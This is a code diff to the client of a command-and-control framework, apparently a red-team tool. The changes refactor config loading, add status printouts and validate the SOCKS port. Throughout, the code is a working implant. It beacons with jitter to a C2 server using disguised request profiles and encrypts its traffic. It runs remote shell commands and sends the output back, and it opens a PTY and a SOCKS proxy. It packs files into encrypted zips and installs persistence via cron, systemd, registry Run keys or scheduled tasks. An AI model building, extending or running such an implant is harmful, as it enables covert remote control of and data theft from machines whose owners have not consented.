@@ -10,8 +10,13 @@ from c2.crypto.encryption import create_cipher
 from c2.client.beacon import jittered_sleep
 from c2.client.commands import run_shell_command, change_directory
 from c2.client.pty_shell import PTYSession
-from config import load_config
-from config.profile_handler import load_profile, build_uri, build_request_headers
+from config import Config, ensure_config, get_port
+from config.profile_handler import (
+    build_request_headers,
+    build_uri,
+    load_profile,
+    resolve_profile_name,
+)
 
 # Module-level SOCKS proxy instance (shared across beacon iterations)
 _socks_proxy = None
@@ -26,43 +31,54 @@ def get_client_identifier():
         return "unknown@unknown@" + str(_time())
 
 
-def run_client(config_path: str = None):
-    config = load_config(config_path)
-    cipher = create_cipher(config.encryption.key)
-    beacon = config.beacon
+def run_client(
+    config: str | Config | None = None,
+    host: str | None = None,
+    port: int | None = None,
+    profile: str | None = None,
+) -> None:
+    cfg = ensure_config(config)
+    cipher = create_cipher(cfg.encryption.key)
+    beacon = cfg.beacon
 
-    profile = None
-    profile_name = config._data.get("profile")
-    if profile_name:
-        profile = load_profile(profile_name)
+    profile_name = resolve_profile_name(profile, cfg)
+    parsed_profile = load_profile(profile_name) if profile_name else None
 
-    base_url = f"http://{config.network.c2_server}:{config.network.port}"
+    server_host = host or cfg.get("network", {}).get("c2_server") or "localhost"
+    server_port = get_port(cfg, port)
+    base_url = f"http://{server_host}:{server_port}"
     client_id = get_client_identifier()
     encrypted_client = cipher.encrypt(client_id.encode()).decode()
 
     proxy = {}
-    if config.http.proxy:
-        proxy = {"http": config.http.proxy, "https": config.http.proxy}
+    if cfg.get("http", {}).get("proxy"):
+        proxy = {"http": cfg.http.proxy, "https": cfg.http.proxy}
 
     pty_session = PTYSession() if sys.platform != "win32" else None
 
+    print(f"C2 client beaconing to {base_url} every ~{beacon.sleep_seconds}s "
+          f"(id {client_id}). Press Ctrl-C to stop.", flush=True)
+    connected = False
+    warned_unreachable = False
+    warned_bad_key = False
+
     def build_headers(request_type="request"):
         """Build request headers with profile rotation applied."""
-        return build_request_headers(profile, request_type)
+        return build_request_headers(parsed_profile, request_type, cfg)
 
     def get_uri(request_type, append=None):
         """Get URI for a request type with profile shaping."""
-        return build_uri(profile, request_type, append)
+        return build_uri(parsed_profile, request_type, append, cfg)
 
     def post_output(message: str, request_type: str = "response"):
         try:
             encrypted = cipher.encrypt(message.encode())
             uri = get_uri(request_type)
 
-            if profile:
-                post_key = profile.get("http", {}).get(request_type, {}).get("post_key", config.http.response_key)
+            if parsed_profile:
+                post_key = parsed_profile.get("http", {}).get(request_type, {}).get("post_key", cfg.http.response_key)
             else:
-                post_key = config.http.response_key
+                post_key = cfg.http.response_key
 
             post(
                 url=f"{base_url}{uri}",
@@ -92,10 +108,23 @@ def run_client(config_path: str = None):
                 proxies=proxy if proxy else None,
                 timeout=30,
             )
+            if not connected:
+                connected = True
+                print(f"connected to {base_url} (polling every ~{beacon.sleep_seconds}s)", flush=True)
+            if resp.status_code == 400 and not warned_bad_key:
+                warned_bad_key = True
+                print(
+                    "server rejected the beacon (HTTP 400): it could not decrypt our "
+                    "identity - check that client and server use the same encryption.key.",
+                    flush=True,
+                )
             if resp.status_code == 404:
                 jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
                 continue
-        except exceptions.RequestException:
+        except exceptions.RequestException as exc:
+            if not warned_unreachable:
+                warned_unreachable = True
+                print(f"cannot reach {base_url} yet ({exc.__class__.__name__}); still retrying.", flush=True)
             jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
             continue
 
@@ -164,7 +193,7 @@ def run_client(config_path: str = None):
             filename = path.basename(filepath)
             try:
                 with AESZipFile(f"{filepath}.zip", "w", compression=ZIP_LZMA, encryption=WZ_AES) as zf:
-                    zf.setpassword(config.encryption.zip_password.encode() if isinstance(config.encryption.zip_password, str) else config.encryption.zip_password)
+                    zf.setpassword(cfg.encryption.zip_password.encode() if isinstance(cfg.encryption.zip_password, str) else cfg.encryption.zip_password)
                     if path.isdir(filepath):
                         post_output(f"{filepath} is a directory. Only files can be zipped.\n")
                     else:
@@ -179,7 +208,7 @@ def run_client(config_path: str = None):
                 continue
             try:
                 with AESZipFile(filepath) as zf:
-                    zf.setpassword(config.encryption.zip_password.encode() if isinstance(config.encryption.zip_password, str) else config.encryption.zip_password)
+                    zf.setpassword(cfg.encryption.zip_password.encode() if isinstance(cfg.encryption.zip_password, str) else cfg.encryption.zip_password)
                     zf.extractall(path.dirname(filepath))
                     post_output(f"{filepath} is now unzipped and decrypted.\n")
             except (FileNotFoundError, PermissionError, OSError):
@@ -208,7 +237,7 @@ def run_client(config_path: str = None):
             _handle_socks_proxy(command, post_output)
 
         elif command.startswith("client persist"):
-            _handle_persistence(command, config, post_output)
+            _handle_persistence(command, cfg, post_output)
 
         elif command.startswith("client module"):
             _handle_module(command, post_output)
@@ -289,6 +318,9 @@ def run_client(config_path: str = None):
             output = run_shell_command(command)
             post_output(output)
 
+        else:
+            post_output(f"Unknown client command: {command}\n")
+
         jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
 
 
@@ -301,7 +333,13 @@ def _handle_socks_proxy(command, post_output):
         return
 
     if parts[2] == "start":
-        port = int(parts[3]) if len(parts) > 3 else 1080
+        try:
+            port = int(parts[3]) if len(parts) > 3 else 1080
+            if not 0 < port < 65536:
+                raise ValueError
+        except ValueError:
+            post_output("Port must be a number between 1 and 65535.\n")
+            return
         try:
             from c2.transport.socks_proxy import SOCKSProxy
             if _socks_proxy is None:
@@ -323,7 +361,7 @@ def _handle_socks_proxy(command, post_output):
         post_output("Usage: client socks start [port]|stop\n")
 
 
-def _handle_persistence(command, config, post_output):
+def _handle_persistence(command, cfg, post_output):
     from c2.modules.persistence import (
         persist_cron, persist_systemd, persist_registry_run,
         persist_scheduled_task,
@@ -338,12 +376,12 @@ def _handle_persistence(command, config, post_output):
     if method == "cron":
         ok, msg = persist_cron()
     elif method == "systemd":
-        name = parts[3] if len(parts) > 3 else config.persistence.systemd_service_name
+        name = parts[3] if len(parts) > 3 else cfg.persistence.systemd_service_name
         ok, msg = persist_systemd(name)
     elif method == "registry":
         ok, msg = persist_registry_run()
     elif method == "task":
-        name = parts[3] if len(parts) > 3 else config.persistence.task_name
+        name = parts[3] if len(parts) > 3 else cfg.persistence.task_name
         ok, msg = persist_scheduled_task(name)
     else:
         post_output(f"Unknown persistence method: {method}\n")
